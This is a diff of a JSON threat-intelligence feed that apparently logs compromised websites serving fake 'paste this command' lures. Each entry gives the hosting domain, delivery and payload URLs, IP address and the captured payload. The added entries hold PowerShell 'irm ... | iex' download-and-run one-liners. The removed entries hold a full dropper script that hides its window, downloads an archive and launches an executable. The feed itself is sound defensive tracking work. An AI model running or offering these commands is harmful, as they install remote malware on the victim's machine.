@@ -1,5 +1,122 @@
 [
   {
+    "UrlDomain": "stagingatria.dreamhosters.com",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [
+      "https://browse-gh-codes.beer/b8a71de1879f252b"
+    ],
+    "IP": [
+      "66.33.207.14"
+    ],
+    "Related": [
+      {
+        "Value": "https://browse-gh-codes.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29937060",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browse-gh-codes.beer/b8a71de1879f252b'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browse-gh-codes.beer/b8a71de1879f252b"
+    ],
+    "ReportId": "cmx696cys0awx0omlmpsn6em7",
+    "ScannedAt": "2026-12-02T15:00:37.333000+00:00"
+  },
+  {
+    "UrlDomain": "riverdogsblues.com",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [
+      "https://browse-gh-codes.beer/4f8fe70655057b65"
+    ],
+    "IP": [
+      "162.215.248.203"
+    ],
+    "Related": [
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browse-gh-codes.beer/4f8fe70655057b65'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browse-gh-codes.beer/4f8fe70655057b65"
+    ],
+    "ReportId": "cmx696byt0awm0omlf5vmiwhz",
+    "ScannedAt": "2026-12-02T15:00:36.010000+00:00"
+  },
+  {
+    "UrlDomain": "hahn-eng.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
+    ],
+    "IP": [
+      "158.106.144.74"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
+    ],
+    "ReportId": "cmx695qgo0av40oml46600ztk",
+    "ScannedAt": "2026-12-02T15:00:08.178000+00:00"
+  },
+  {
+    "UrlDomain": "www.cybernet.co.tz",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
+    ],
+    "IP": [
+      "41.222.56.187"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
+    ],
+    "ReportId": "cmx695m350aua0oml6iia04hf",
+    "ScannedAt": "2026-12-02T15:00:02.522000+00:00"
+  },
+  {
+    "UrlDomain": "www.yvmovepaddle.com",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browse-gh-codes.beer/d5cb55f30c0592e6"
+    ],
+    "IP": [
+      "100.24.213.253"
+    ],
+    "Related": [],
+    "Payload": "irm 'browse-gh-codes.beer/d5cb55f30c0592e6'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browse-gh-codes.beer/d5cb55f30c0592e6"
+    ],
+    "ReportId": "cmx695fsj0ats0oml527ogzff",
+    "ScannedAt": "2026-12-02T14:59:54.342000+00:00"
+  },
+  {
     "UrlDomain": "bauaban.com",
     "DeliveryUrl": [
       "stratuta.com"
@@ -11178,43 +11295,5 @@
     ],
     "ReportId": "cmww9msi40h9z0nmltnw91xnl",
     "ScannedAt": "2026-11-25T15:15:42.220000+00:00"
-  },
-  {
-    "UrlDomain": "sandyshoresafricasafaris.com",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "87.98.144.94"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmww916jk0gnq0nmlq4t65iu0",
-    "ScannedAt": "2026-11-25T14:58:53.972000+00:00"
-  },
-  {
-    "UrlDomain": "caybasi-nakliyat.cyou",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "172.67.156.142"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmww906yr0gmv0nmlj39zrujh",
-    "ScannedAt": "2026-11-25T14:58:07.878000+00:00"
   }
 ]
